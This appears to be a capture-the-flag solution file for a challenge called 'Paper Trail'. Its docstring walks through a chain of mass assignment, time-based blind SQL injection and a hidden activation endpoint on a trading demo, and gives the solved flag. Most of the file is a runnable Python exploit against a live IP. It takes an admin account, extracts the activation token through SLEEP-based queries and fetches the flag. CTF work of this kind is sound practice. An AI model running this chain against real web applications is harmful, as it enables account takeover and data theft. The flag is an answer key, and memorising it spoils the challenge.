@@ -1,0 +1,196 @@
+"""
+================================================================================
+ CHALLENGE : Paper Trail (250)  -  BYPASS CTF
+ TARGET    : https://16.178.198.97:8446   (Vantage Markets paper-trading demo)
+ FLAG      : bypass{f5b39799929fb13f268d5c13}
+ AUTHOR    : devjr
+================================================================================
+
+NOTE ON REPRODUCIBILITY
+-----------------------
+This is a LIVE web target, so the flag value is fixed but the exploit must be
+re-run against the server. The script at the bottom (paper_trail.py) performs the
+entire attack from scratch and prints the flag. Run it with:
+
+    python paper_trail.py                 # uses the default host below
+    python paper_trail.py https://HOST:PORT
+
+Only needs Python 3 + curl (both already present on this machine). No 3rd-party
+libraries. Typical runtime ~1-2 minutes (the token is pulled one hex nibble at a
+time over a blind time-based SQL-injection channel).
+
+--------------------------------------------------------------------------------
+RECON
+--------------------------------------------------------------------------------
+The site is a tiny trading demo. The login page JS reveals the API:
+
+    POST /api/register   {username,email,password}      -> create account
+    POST /api/login      {username,password}            -> session cookie (connect.sid)
+    POST /api/activation-probe {username,probe}          <-- odd endpoint
+    GET  /api/me                                         -> {username,role,balance}
+    GET  /api/stocks ; POST /api/positions/open|close    -> trading
+    /dashboard.html , /settings.html
+
+settings.html fetches GET /api/admin/flag and shows it ONLY `if (me.role==='admin')`.
+That check is client-side; the real gate is server-side:
+
+    GET /api/admin/flag        (as a normal user) -> 403 {"error":"forbidden"}
+
+So we need an ADMIN SESSION. The challenge hint ("a slightly different request",
+page name "Paper Trail") points at /api/activation-probe.
+
+--------------------------------------------------------------------------------
+THE BUGS (chained)
+--------------------------------------------------------------------------------
+1. MASS ASSIGNMENT on /api/register
+   Sending {"role":"admin"} creates an admin account -- but admin accounts come
+   back inactive: login returns 403 {"error":"account not active"}. (Only the
+   exact string "admin" is honoured; any other value is stored as "user".)
+
+2. BLIND SQL INJECTION in /api/activation-probe  (the "paper trail")
+   The login JS, on "account not active", polls:
+       POST /api/activation-probe {username:<u>, probe:"1=1"}
+   The `probe` field is concatenated into a SQL query of the shape
+       SELECT ... FROM users WHERE username = '<username>' AND (<probe>)
+   It is read-only and totally blind (always returns {"status":"ok"}), but it is
+   injectable. Time-based oracle (MySQL/MariaDB):
+       probe = "1=1 AND (SELECT CASE WHEN (<cond>) THEN (SELECT SLEEP(3)) ELSE 1 END)"
+   IMPORTANT: the SLEEP only fires if <username> matches a real row, so the probe
+   `username` must be an existing account (we use the one we just registered).
+
+3. HIDDEN ACTIVATION ENDPOINT /api/activate
+   POST /api/activate {username, token}. The `users` table has an
+   `activation_token` column (32-char random hex). Supplying the correct token
+   flips is_active=1: {"activated":true}.
+
+PUT TOGETHER:
+   register admin  ->  read our own activation_token via the blind SQLi
+   ->  /api/activate  ->  log in (now active, role=admin)  ->  GET /api/admin/flag
+
+Schema learned via the injection (information_schema):
+   db `vantage`, tables: users, stocks, positions
+   users columns: id, username, email, password_hash(bcrypt), role, is_active,
+                  balance, created_at, activation_token
+The flag is NOT in the DB -- /api/admin/flag returns it from the server env, which
+is why an admin session (not just SQL read access) is required.
+
+Note: the backend restarts periodically (intermittent 502s) and re-seeds the DB,
+so the whole chain must complete inside one window. The script extracts the 32
+nibbles in parallel (threaded) to finish in ~60s, then activates immediately.
+
+================================================================================
+ This .txt IS a runnable Python 3 script. The exploit code follows below.
+================================================================================
+"""
+import os, sys, subprocess, time, json
+from concurrent.futures import ThreadPoolExecutor
+
+T = sys.argv[1] if len(sys.argv) > 1 else "https://16.178.198.97:8446"
+SLEEP = 3.0        # seconds the DB sleeps when a condition is TRUE
+THRESH = 2.0       # response time above which we read TRUE
+HEX = "0123456789abcdef"
+
+def curl(args, tries=8):
+    """curl with retry past the backend's intermittent 502s. -k: self-signed TLS."""
+    for _ in range(tries):
+        out = subprocess.run(["curl", "-sk", "-m", "25"] + args,
+                             capture_output=True, text=True).stdout
+        if "502 Bad Gateway" not in out:
+            return out
+        time.sleep(1.0)
+    return out
+
+def post(ep, body, cookie=None):
+    a = ["-X", "POST", T + ep, "-H", "Content-Type: application/json",
+         "-d", body, "-w", "\n%{http_code}"]
+    if cookie:
+        a += ["-c", cookie, "-b", cookie]
+    return curl(a)
+
+def ask(cond, puser, tries=8):
+    """Blind boolean oracle via time-based SQLi. puser must be an EXISTING user
+    so the injected row-level SLEEP actually executes."""
+    probe = "1=1 AND (SELECT CASE WHEN (%s) THEN (SELECT SLEEP(%s)) ELSE 1 END)" % (cond, SLEEP)
+    body = json.dumps({"username": puser, "probe": probe})
+    for _ in range(tries):
+        r = subprocess.run(["curl", "-sk", "-m", "25", "-o", os.devnull,
+                            "-w", "%{http_code} %{time_total}",
+                            "-X", "POST", T + "/api/activation-probe",
+                            "-H", "Content-Type: application/json", "-d", body],
+                           capture_output=True, text=True).stdout
+        try:
+            code, t = r.split(); t = float(t)
+        except ValueError:
+            time.sleep(1); continue
+        if code != "502":
+            return t > THRESH
+        time.sleep(1)
+    return False
+
+def register_admin(u):
+    for _ in range(12):
+        r = post("/api/register", json.dumps(
+            {"username": u, "email": u + "@t.com", "password": "p", "role": "admin"}))
+        if "registered" in r or "exists" in r:
+            return True
+        time.sleep(1.5)
+    return False
+
+def getchar(u, i):
+    """Recover hex nibble i (1-based) of u's activation_token via binary search."""
+    e = "(SELECT activation_token FROM users WHERE username='%s' LIMIT 1)" % u
+    lo, hi = 0, 16
+    while hi - lo > 1:
+        mid = (lo + hi) // 2
+        if ask("BINARY SUBSTRING(%s,%d,1) >= BINARY '%s'" % (e, i, HEX[mid]), u):
+            lo = mid
+        else:
+            hi = mid
+    return i, HEX[lo]
+
+# Low concurrency: the backend is fragile and over-parallel SLEEP queries saturate
+# its DB pool and corrupt the timing oracle. 3 workers is a safe speed/reliability mix.
+def extract_token(u, workers=3):
+    res = {}
+    with ThreadPoolExecutor(max_workers=workers) as ex:
+        for i, c in ex.map(lambda i: getchar(u, i), range(1, 33)):
+            res[i] = c
+    return "".join(res[i] for i in range(1, 33))
+
+def db_verify(u, tok):
+    return ask("BINARY (SELECT activation_token FROM users WHERE username='%s' LIMIT 1)"
+               "=BINARY '%s'" % (u, tok), u)
+
+def main():
+    # Self-correcting loop: the blind oracle can misread a nibble under server
+    # stress, so we only proceed once the extracted token is confirmed against the
+    # DB. If a reset wiped the account mid-extraction, we register a fresh one.
+    tok = u = None
+    for attempt in range(1, 9):
+        u = "pt" + str(int(time.time()))[-6:] + str(attempt)
+        print("[*] attempt %d  user=%s" % (attempt, u), flush=True)
+        if not register_admin(u):
+            print("    register failed, retrying"); continue
+        t0 = time.time()
+        tok = extract_token(u)
+        good = db_verify(u, tok)
+        print("[.] token=%s  (%.0fs)  verified=%s" % (tok, time.time() - t0, good), flush=True)
+        if good:
+            break
+        tok = None
+    if not tok:
+        print("!! could not extract a verified token"); return
+    print("[*] target :", T)
+    print("[1] register admin via mass assignment  (role=admin -> inactive)")
+    print("[2] activation_token via blind SQLi  ->", tok)
+    print("[3] activate ->", post("/api/activate",
+          json.dumps({"username": u, "token": tok})).replace("\n", " | "))
+    print("[4] login    ->", post("/api/login",
+          json.dumps({"username": u, "password": "p"}), cookie="s.txt").replace("\n", " | "))
+    print("[5] /api/me  ->", curl(["-b", "s.txt", T + "/api/me",
+          "-w", "\n%{http_code}"]).replace("\n", " | "))
+    flag = curl(["-b", "s.txt", T + "/api/admin/flag", "-w", "\n%{http_code}"])
+    print("[6] FLAG     ->", flag.replace("\n", " | "))
+
+if __name__ == "__main__":
+    main()
